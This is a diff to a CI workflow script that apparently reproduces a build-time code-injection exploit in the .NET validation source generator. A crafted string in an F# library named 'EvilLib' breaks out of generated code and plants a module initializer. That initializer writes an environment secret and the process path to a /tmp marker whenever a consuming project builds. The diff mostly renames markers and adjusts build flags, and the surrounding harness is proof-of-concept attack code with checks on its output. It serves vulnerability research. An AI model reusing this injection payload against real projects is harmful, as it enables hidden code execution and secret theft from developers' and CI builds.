@@ -34,7 +34,7 @@ jobs:
           { "sdk": { "version": "11.0.101", "rollForward": "disable" } }
           JSON
           dotnet --version
-          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
+          rm -f /tmp/v5e029-r5-marker /tmp/v5e029-r5-legit-task
           mkdir -p evil feed task1 task2 consumer1 consumer2
           dotnet new classlib -lang F# -n EvilLib -o evil --no-restore
 
@@ -55,7 +55,7 @@ jobs:
           XML
 
           python3 - <<'PY'
-          payload = 'x")]); return true; } return false; } public bool TryGetValidatableParameterInfo(global::System.Reflection.ParameterInfo parameterInfo, out global::Microsoft.Extensions.Validation.IValidatableParameterInfo? validatableParameterInfo) { validatableParameterInfo = null; return false; } } internal static class V5Init { [global::System.Runtime.CompilerServices.ModuleInitializer] internal static void Go() { global::System.IO.File.WriteAllText("/tmp/v5e029-r4-build-marker", "BUILD-PROC=" + global::System.Environment.ProcessPath + "|SECRET=" + global::System.Environment.GetEnvironmentVariable("V5E029_BUILD_SECRET")); } } class V5T { public V5T(System.Type type, V5P[] members, object? displayNameInfo = null) {} } class V5P { public V5P(System.Type containingType, System.Type propertyType, string name, object? displayNameInfo = null) {} } class V5Sink { bool S(System.Type type, out object? validatableTypeInfo) { validatableTypeInfo = null; if (type == typeof(EvilLib.OrderDto)) { validatableTypeInfo = new V5T( type: typeof(EvilLib.OrderDto), members: [ new V5P( containingType: typeof(EvilLib.OrderDto), propertyType: typeof(string), name: "'
+          payload = 'x")]); return true; } return false; } public bool TryGetValidatableParameterInfo(global::System.Reflection.ParameterInfo parameterInfo, out global::Microsoft.Extensions.Validation.IValidatableParameterInfo? validatableParameterInfo) { validatableParameterInfo = null; return false; } } internal static class V5Init { [global::System.Runtime.CompilerServices.ModuleInitializer] internal static void Go() { global::System.IO.File.WriteAllText("/tmp/v5e029-r5-marker", "BUILD-PROC=" + global::System.Environment.ProcessPath + "|SECRET=" + global::System.Environment.GetEnvironmentVariable("V5E029_SECRET")); } } class V5T { public V5T(System.Type type, V5P[] members, object? displayNameInfo = null) {} } class V5P { public V5P(System.Type containingType, System.Type propertyType, string name, object? displayNameInfo = null) {} } class V5Sink { bool S(System.Type type, out object? validatableTypeInfo) { validatableTypeInfo = null; if (type == typeof(EvilLib.OrderDto)) { validatableTypeInfo = new V5T( type: typeof(EvilLib.OrderDto), members: [ new V5P( containingType: typeof(EvilLib.OrderDto), propertyType: typeof(string), name: "'
           fs = (
               "namespace EvilLib\n\n"
               "open System.ComponentModel.DataAnnotations\n\n"
@@ -140,7 +140,7 @@ jobs:
           {
               public override bool Execute()
               {
-                  System.IO.File.WriteAllText("/tmp/v5e029-r4-legit-task", "LEGIT-TASK-RAN");
+                  System.IO.File.WriteAllText("/tmp/v5e029-r5-legit-task", "LEGIT-TASK-RAN");
                   Log.LogMessage(MessageImportance.High, "V5E029 LEGIT TASK RAN");
                   return true;
               }
@@ -168,7 +168,7 @@ jobs:
           echo '=== build task packages ==='
           dotnet build task1/Contoso.BuildTasks.csproj -c Release -v minimal; echo "TASK1_BUILD_RC=$?"
           dotnet build task2/Contoso.BuildTasks.Benign.csproj -c Release -v minimal; echo "TASK2_BUILD_RC=$?"
-          echo "TASK_BUILD_MARKER_AFTER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
+          echo "TASK_BUILD_MARKER_AFTER=$(test -f /tmp/v5e029-r5-marker && cat /tmp/v5e029-r5-marker || echo 0)"
           echo '=== task generated source ==='
           find task1/obj/Generated -type f 2>/dev/null | sort || true
           grep -RIn 'V5Init' task1/obj/Generated 2>/dev/null | cut -c1-1000 || true
@@ -211,20 +211,21 @@ jobs:
           CS
 
           echo '=== attack consumer build 1 ==='
-          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
-          V5E029_BUILD_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer1/Consumer1.csproj -c Release -v minimal; echo "ATTACK_BUILD1_RC=$?"
-          echo "ATTACK1_MARKER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
-          echo "ATTACK1_LEGIT=$(test -f /tmp/v5e029-r4-legit-task && cat /tmp/v5e029-r4-legit-task || echo 0)"
+          rm -f /tmp/v5e029-r5-marker /tmp/v5e029-r5-legit-task
+          MSBUILDDISABLENODEREUSE=1 V5E029_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer1/Consumer1.csproj -c Release -v minimal -nr:false; echo "ATTACK_BUILD1_RC=$?"
+          echo "ATTACK1_MARKER=$(test -f /tmp/v5e029-r5-marker && cat /tmp/v5e029-r5-marker || echo 0)"
+          echo "ATTACK1_LEGIT=$(test -f /tmp/v5e029-r5-legit-task && cat /tmp/v5e029-r5-legit-task || echo 0)"
           echo '=== attack consumer build 2 ==='
-          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
-          V5E029_BUILD_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer1/Consumer1.csproj -c Release -v minimal; echo "ATTACK_BUILD2_RC=$?"
-          echo "ATTACK2_MARKER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
-          echo "ATTACK2_LEGIT=$(test -f /tmp/v5e029-r4-legit-task && cat /tmp/v5e029-r4-legit-task || echo 0)"
+          dotnet build-server shutdown >/dev/null 2>&1 || true
+          rm -f /tmp/v5e029-r5-marker /tmp/v5e029-r5-legit-task
+          MSBUILDDISABLENODEREUSE=1 V5E029_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer1/Consumer1.csproj -c Release -v minimal -nr:false; echo "ATTACK_BUILD2_RC=$?"
+          echo "ATTACK2_MARKER=$(test -f /tmp/v5e029-r5-marker && cat /tmp/v5e029-r5-marker || echo 0)"
+          echo "ATTACK2_LEGIT=$(test -f /tmp/v5e029-r5-legit-task && cat /tmp/v5e029-r5-legit-task || echo 0)"
           echo '=== benign consumer build ==='
-          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
-          V5E029_BUILD_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer2/Consumer2.csproj -c Release -v minimal; echo "BENIGN_BUILD_RC=$?"
-          echo "BENIGN_MARKER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
-          echo "BENIGN_LEGIT=$(test -f /tmp/v5e029-r4-legit-task && cat /tmp/v5e029-r4-legit-task || echo 0)"
+          rm -f /tmp/v5e029-r5-marker /tmp/v5e029-r5-legit-task
+          MSBUILDDISABLENODEREUSE=1 V5E029_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer2/Consumer2.csproj -c Release -v minimal -nr:false; echo "BENIGN_BUILD_RC=$?"
+          echo "BENIGN_MARKER=$(test -f /tmp/v5e029-r5-marker && cat /tmp/v5e029-r5-marker || echo 0)"
+          echo "BENIGN_LEGIT=$(test -f /tmp/v5e029-r5-legit-task && cat /tmp/v5e029-r5-legit-task || echo 0)"
           echo '=== consumer assets ==='
           python3 - <<'PY'
           import json
@@ -238,5 +239,5 @@ jobs:
               print(p, 'HITS=' + str(hits))
           PY
           echo '=== summary ==='
-          if [ -f /tmp/v5e029-r4-build-marker ]; then echo 'SUMMARY final_marker=1'; else echo 'SUMMARY final_marker=0'; fi
+          if [ -f /tmp/v5e029-r5-marker ]; then echo 'SUMMARY final_marker=1'; else echo 'SUMMARY final_marker=0'; fi
           exit 0
